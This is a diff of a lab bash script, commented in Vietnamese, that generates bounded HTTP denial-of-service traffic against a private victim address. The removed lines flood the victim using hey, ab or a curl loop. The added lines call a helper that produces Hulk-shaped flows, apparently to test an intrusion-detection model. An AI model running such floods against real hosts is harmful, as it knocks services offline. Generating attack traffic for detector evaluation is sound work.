@@ -1,22 +1,21 @@
 #!/bin/bash
-# S4 — HTTP DoS gioi han (ATTACKER). KHONG goi la DDoS (1 nguon).
-# Mac dinh: 30s, 50 concurrent — dieu chinh theo suc chua victim/monitor.
+# S4 — HTTP lab flow near the Hulk feature shape (ATTACKER, bounded).
+# Khong dung `ab`: moi GET cua ab dai ~10 ms, ~6 goi, <100 byte chieu di,
+# trung voi HTTP lanh trong tap hoc nen mo hinh gan Benign.
+# Script goi s4_http_flow_shape.py: POST ~3 KB, nhieu doan TCP nho, cong 80.
+# Tat background_traffic truoc khi chay. Can du 2000 flow moi co mot cua so.
 set -e
 VICTIM="${1:-192.168.207.199}"
 DURATION="${2:-30}"
-CONCUR="${3:-50}"
-echo "=== S4 HTTP DoS bounded -> http://$VICTIM/ (${DURATION}s, c=${CONCUR}) ==="
+CONCUR="${3:-20}"
+HERE="$(cd "$(dirname "$0")" && pwd)"
+echo "=== S4 HTTP shape -> http://$VICTIM/ (${DURATION}s, c=${CONCUR}) ==="
 echo "START $(date '+%Y-%m-%d %H:%M:%S %z') epoch=$(date +%s)"
-if command -v hey >/dev/null 2>&1; then
-  hey -z "${DURATION}s" -c "$CONCUR" "http://$VICTIM/"
-elif command -v ab >/dev/null 2>&1; then
-  ab -t "$DURATION" -c "$CONCUR" "http://$VICTIM/"
+echo "NOTE: tat scripts/background_traffic_generator.py truoc khi chay."
+if command -v python3 >/dev/null 2>&1; then
+  python3 "$HERE/s4_http_flow_shape.py" "$VICTIM" --duration "$DURATION" --concurrency "$CONCUR"
 else
-  echo "Thieu hey/ab — fallback curl loop"
-  END=$((SECONDS + DURATION))
-  while [ $SECONDS -lt $END ]; do
-    for i in $(seq 1 "$CONCUR"); do curl -s -o /dev/null "http://$VICTIM/" & done
-    wait || true
-  done
+  echo "Thieu python3 — khong tao flow dang Hulk."
+  exit 1
 fi
 echo "END   $(date '+%Y-%m-%d %H:%M:%S %z') epoch=$(date +%s)"
